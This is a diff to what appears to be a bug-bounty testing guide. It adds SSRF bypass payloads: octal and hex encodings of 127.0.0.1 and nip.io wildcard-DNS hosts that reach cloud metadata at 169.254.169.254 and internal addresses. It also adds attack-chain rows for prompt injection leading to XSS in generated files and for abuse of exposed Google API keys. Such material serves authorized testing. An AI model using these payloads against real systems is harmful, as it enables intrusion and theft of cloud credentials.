@@ -111,12 +111,21 @@ http://localhost:10.96.0.1:443  # Kubernetes API server
 ```bash
 # All of these map to 127.0.0.1:
 http://2130706433          # decimal
-http://0177.0.0.1          # octal
-http://0x7f.0x0.0x0.0x1   # hex
+http://0177.0.0.1          # dotted octal
+http://017700000001        # packed octal (single integer)
+http://0x7f.0x0.0x0.0x1   # dotted hex
+http://0x7f000001          # packed hex (single integer)
 http://127.1               # short form
+http://127.0.0.0           # subnet/shorthand tricks
 http://[::1]               # IPv6 loopback
 http://[::ffff:127.0.0.1]  # IPv4-mapped IPv6
 http://[::ffff:0x7f000001] # mixed hex IPv6
+
+# Wildcard DNS — hostname allowlist vs IP blocklist (nip.io / sslip.io / xip.io)
+http://127.0.0.1.nip.io/
+http://2130706433.nip.io/
+http://169.254.169.254.nip.io/latest/meta-data/
+http://foo.10.0.0.5.nip.io/
 
 # DNS rebinding: A→external, then resolves to internal after allowlist check
 
@@ -1634,7 +1643,8 @@ These are valid ONLY when combined with a chain that proves real impact:
 | Rate limit bypass | + OTP/token brute force succeeding | Medium/High |
 | SSRF DNS-only | + internal service access + data retrieval | Medium |
 | Host header injection | + password reset email uses it | High |
-| Prompt injection | + reads other user's data (IDOR) OR exfil OR RCE | High |
+| Prompt injection | + reads other user's data (IDOR) OR exfil OR RCE OR generated-file XSS (PPT/HTML) | High |
+| Exposed Google API key (AIza) | + Identity Toolkit signUp/signIn unrestricted, OR app trusts email domain without verify → internal/admin | High/Critical |
 | S3 bucket listing | + JS bundles with API keys/OAuth secrets | Medium/High |
 | Self-XSS | + CSRF to trigger it on victim | Medium |
 | Subdomain takeover | + OAuth redirect_uri registered at that subdomain | Critical |
